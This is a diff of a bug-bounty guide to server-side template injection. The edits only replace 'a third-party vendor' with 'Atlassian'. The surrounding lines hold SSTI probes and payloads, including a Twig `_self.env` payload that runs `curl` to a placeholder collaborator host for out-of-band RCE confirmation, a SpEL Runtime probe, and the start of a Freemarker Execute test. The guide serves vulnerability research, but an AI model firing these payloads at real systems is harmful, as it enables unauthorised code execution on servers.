@@ -25,7 +25,7 @@ Server-side template injection is the easiest path from "reflected input" to "re
 - **Why it matters:** Spring SpEL injection bridges SSTI and RCE; the boundary is mostly nominal. Always probe Spring apps with both `${T(java.lang.Runtime)...}` (template context) and the headers documented in `hunt-rce`.
 
 ### Velocity / Twig / Freemarker SSTI in disclosed bounty programs
-- **Source:** HackerOne and Bugcrowd hacktivity feeds, body of disclosed SSTI reports across Uber, Shopify, a third-party vendor, GitLab, and others over many years. Cite the class as widely-documented rather than individual report IDs.
+- **Source:** HackerOne and Bugcrowd hacktivity feeds, body of disclosed SSTI reports across Uber, Shopify, Atlassian, GitLab, and others over many years. Cite the class as widely-documented rather than individual report IDs.
 - **Pattern shape:** A user-supplied template field (email subject, invoice line item, dashboard title, "preview your message" feature, CMS WYSIWYG) is rendered server-side through Velocity / Twig / Freemarker. The renderer is the same one the application uses for *legitimate* templates, so the operator has access to whatever the template language allows. In most disclosed cases, the engine's RCE primitive was reachable directly because no sandbox was applied to user-supplied templates.
 - **Key trick:** SSTI almost always lives in features where the developer *intentionally* lets users write template syntax (email subject lines that embed `{{ first_name }}`, CMS preview, marketing automation). The vulnerability is "we let users write templates without sandboxing them" — not "we accidentally rendered user input."
 - **Why it matters:** The hunt is "find the feature that says users can use placeholders." That feature is the SSTI candidate. Marketing automation, transactional email designers, and PDF invoice generators are perennial wins.
@@ -82,7 +82,7 @@ Server-side template injection is the easiest path from "reflected input" to "re
 - **Validation:** Output of `id` (or whatever shell command) appears in response body, or OOB callback from `{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("curl http://<collab>/")}}`.
 - **Pay-grade rationale:** Critical. Twig escapes happen, but `_self.env` was the canonical bypass for years.
 
-### Freemarker (Java — Apache OFBiz, Liferay, a third-party vendor Confluence)
+### Freemarker (Java — Apache OFBiz, Liferay, Atlassian Confluence)
 - **When to suspect:** `${7*7}` returned `49`. Java backend (Java exceptions, `X-Powered-By: Servlet`, Tomcat/Jetty signatures).
 - **Test:** `?new()` constructor on `Execute` utility:
   ```
